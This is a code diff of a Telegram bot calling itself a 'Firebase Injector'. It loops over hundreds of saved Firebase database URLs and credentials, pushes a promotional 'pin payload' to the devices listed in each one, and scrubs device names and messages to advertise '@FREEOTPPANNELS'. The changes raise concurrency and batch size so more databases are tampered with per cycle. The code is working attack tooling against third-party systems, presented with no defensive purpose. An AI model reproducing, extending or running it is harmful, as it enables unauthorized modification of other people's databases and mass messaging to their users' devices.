@@ -34,7 +34,7 @@ _loop_lock = asyncio.Lock()
 _inject_lock = asyncio.Lock()
 
 CHECK_HEADER = "CHECK BY - @FREEOTPPANNELS 🔥\n"
-_cycle_cursor = 0  # round-robin index across all saved DBs
+_cycle_cursor = 0
 
 
 def is_owner(update: Update) -> bool:
@@ -109,7 +109,6 @@ async def send_checker_file(bot, chat_id: int, urls: list[str], caption: str):
 
 
 async def inject_batch(dbs_batch, app=None):
-    """Process up to 5 DBs, send owner log for each DB where send happened."""
     s = await get_settings()
     payload = make_pin_payload(s["sender"], s["message"])
     new_name = s["device_name"]
@@ -118,22 +117,25 @@ async def inject_batch(dbs_batch, app=None):
     total_ok = 0
     lines = []
 
+    sem_db = asyncio.Semaphore(10)
+
     async def handle_db(db):
         nonlocal total_dev, total_ok
         url = db["url"]
         auth = db.get("auth")
-        try:
-            r = await asyncio.wait_for(
-                fb.process_db(url, auth, payload, new_name, max_devices=200),
-                timeout=25.0,
-            )
-        except asyncio.TimeoutError:
-            r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": "timeout"}
-        except Exception as e:
-            r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": str(e)}
+        async with sem_db:
+            try:
+                r = await asyncio.wait_for(
+                    fb.process_db(url, auth, payload, new_name, max_devices=80),
+                    timeout=12.0,
+                )
+            except asyncio.TimeoutError:
+                r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": "timeout"}
+            except Exception as e:
+                r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": str(e)}
 
         if not r["ok"]:
-            lines.append(f"• {short(url)} — ⚠ timeout/unreachable (kept)")
+            lines.append(f"• {short(url)} — ⚠ skipped (timeout/locked)")
             return
 
         st = r.get("stats") or {}
@@ -168,10 +170,6 @@ async def inject_batch(dbs_batch, app=None):
 
 
 async def inject_all_once(notify_dead: bool = False, app=None, only_new_urls: list[str] | None = None):
-    """
-    One cycle: process up to 5 DBs (round-robin across all saved DBs).
-    Keeps loop fast so no timeout issues on 350+ DBs.
-    """
     global _cycle_cursor
     if _inject_lock.locked():
         return "⏳ Previous cycle still running — skipped."
@@ -187,7 +185,7 @@ async def inject_all_once(notify_dead: bool = False, app=None, only_new_urls: li
         if not dbs:
             return "No matching DBs."
 
-        batch_size = 5
+        batch_size = 40
         if len(dbs) <= batch_size:
             batch = dbs
         else:
@@ -289,12 +287,12 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     s = await get_settings()
     count = await count_databases()
     text = (
-        "🤖 <b>Dotbhai Firebase Injector v7.1 — Owner Panel</b>\n\n"
+        "🤖 <b>Dotbhai Firebase Injector v7.3 — Owner Panel</b>\n\n"
         f"Saved DBs: <b>{count}</b>\n"
         f"Loop interval: <b>{s['interval']}s</b> (Auto-loop ON)\n"
         f"Hourly report: <b>{REPORT_INTERVAL // 60} min</b>\n"
-        "Batch size: 5 DBs / cycle | max 200 devices / DB / cycle\n"
-        "Instant user/admin reply. Send logs per DB."
+        "Batch size: 40 DBs / cycle | max 80 devices / DB / cycle\n"
+        "Nuclear scrub: ANY old name/link/message → @FREEOTPPANNELS 🔥"
     )
     await update.message.reply_text(text, reply_markup=main_menu_kb(), parse_mode="HTML")
 
@@ -674,7 +672,7 @@ def main():
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
     app.add_handler(CallbackQueryHandler(button))
 
-    log.info("Dotbhai bot v7.1 booting...")
+    log.info("Dotbhai bot v7.3 booting...")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
